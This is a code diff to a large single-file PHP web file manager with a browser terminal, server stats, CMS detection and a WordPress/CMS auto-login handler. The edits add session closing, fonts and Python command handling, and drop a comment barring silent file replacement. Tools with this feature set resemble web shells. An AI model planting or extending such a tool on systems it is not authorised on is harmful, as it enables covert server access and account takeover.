         echo json_encode(['php'=>PHP_VERSION,'os'=>PHP_OS.' '.php_uname('r'),'server'=>$_SERVER['SERVER_SOFTWARE']??'PHP Built-in','memory_limit'=>ini_get('memory_limit'),'mem_usage'=>fmtSz(memory_get_usage(true)),'mem_peak'=>fmtSz(memory_get_peak_usage(true)),'upload_max'=>ini_get('upload_max_filesize'),'post_max'=>ini_get('post_max_size'),'max_exec'=>ini_get('max_execution_time').'s','exts'=>get_loaded_extensions(),'disk_total'=>fmtSz(@disk_total_space(__DIR__)?:0),'disk_free'=>fmtSz(@disk_free_space(__DIR__)?:0),'sapi'=>PHP_SAPI,'tz'=>date_default_timezone_get(),'cwd'=>getcwd(),'timezone'=>date_default_timezone_get(),'php_version'=>PHP_VERSION,'mem_limit'=>ini_get('memory_limit'),'peak'=>fmtSz(memory_get_peak_usage(true)),'post_max'=>ini_get('post_max_size'),'load'=>$ss['load'],
             'load'=>$ss['load'],'mem_total'=>fmtSz($ss['mem_total']),'mem_used'=>fmtSz($ss['mem_used']),'mem_pct'=>$ss['mem_pct'],'uptime'=>fmtUptime($ss['uptime']),'hostname'=>$ss['hostname'],'server_ip'=>$ss['server_ip'],'client_ip'=>$ss['client_ip'],'disk_pct'=>$ss['disk_pct'],'cpu_cores'=>$ss['cpu_cores'],'cpu_model'=>$ss['cpu_model'],'mem'=>$ss['mem'],'ram_pct'=>$ss['ram_pct'],'disk'=>$ss['disk']]);exit;
     }
-    if($xop==='svlite'){echo json_encode($fm->sysStats());exit;}
+    if($xop==='svlite'){@session_write_close();echo json_encode($fm->sysStats());exit;}
     if($xop==='errlog'){
         if(empty($_SESSION['fm_admin'])){echo json_encode(['error'=>'Admins only.']);exit;}
         echo json_encode($fm->getErrLog(300));exit;
@@ -42553,7 +42785,7 @@ if(isset($_GET['x'])){
     if($xop==='wp_auto_login'||$xop==='cms_auto_login'){
         if(empty($_SESSION['fm_admin'])){echo json_encode(['ok'=>false]);exit;}
         if($_SERVER['REQUEST_METHOD']!=='POST'||!isset($_POST['csrf_token'])||$_POST['csrf_token']!==$_SESSION['csrf_token']){echo json_encode(['ok'=>false]);exit;}
-        echo json_encode($fm->wpAutomationAutoLogin());exit;
+        @session_write_close();echo json_encode($fm->wpAutomationAutoLogin());exit;
     }
     if($xop==='cmsdetect'){
         if(empty($_SESSION['fm_admin'])){echo json_encode(['error'=>'Admins only.']);exit;}
@@ -43249,11 +43481,9 @@ if(isset($_GET['x'])){
         echo json_encode(['ok'=>$ok1,'reload'=>true]);exit;
     }
     if($xop==='guardian_autocheck'){
-        /* Check-only pass fired when an admin opens the manager's main folder.
-           It must never silently replace the local file: the yellow notice
-           sends the admin to the explicit Guardian action for review/apply. */
         if(empty($_SESSION['fm_admin'])){echo json_encode(['ok'=>false]);exit;}
         if(!isset($_POST['csrf_token'])||$_POST['csrf_token']!==$_SESSION['csrf_token']){echo json_encode(['ok'=>false]);exit;}
+        @session_write_close();
         $requestedPath='';
         if(isset($_POST['fm_path_b64'])){$decoded=@base64_decode($_POST['fm_path_b64'],true);if($decoded!==false)$requestedPath=$decoded;}
         $mainPath=realpath(__DIR__);$currentPath=realpath($requestedPath?:$fm->getCwd());
@@ -46291,7 +46521,7 @@ button.rc-row{cursor:pointer}
 .term-status-graph{width:44px;height:16px;background:#0e0e0e;border:1px solid #3a3a3a;overflow:hidden;display:inline-block;vertical-align:middle;flex-shrink:0}
 .term-status-graph canvas{width:100%;height:100%;display:block}
 /* the terminal face belongs to the terminal; every strip around it is normal UI text */
-.term-scroll,.term-scroll *{font-family:'TerminalTMT',monospace!important;font-variant-ligatures:none}
+.term-scroll,.term-scroll *{font-family:'TerminalTMT','JetBrains Mono','Cascadia Mono','Consolas','Courier New','Segoe UI Symbol','Noto Sans Arabic',monospace!important;font-variant-ligatures:none}
 /* R51 · the console is not an island: its own face runs through every bar around it.
    Text the eye reads as prose (the menu words) keeps the system face at the same
    size and weight, so the window reads as one program, not a terminal in a page. */
@@ -64794,7 +65024,8 @@ function liveNormalizePyCmd(cmd){
   if(mPy){
     const rest=String(mPy[2]||'').trim();
     if(rest==='')return 'python3 -i';
-    if(/^(?:--version|-V|--help|-h|-c\s)/.test(rest))return null;
+    if(/^(?:--version|-V|--help|-h)/.test(rest))return null;
+    if(/^-c\s/.test(rest)&&!/\binput\s*\(/.test(rest))return null;
     if(rest.indexOf('-u')<0&&/\.py(\s|$)/i.test(rest))return mPy[1]+' -u '+rest;
     return c;
   }
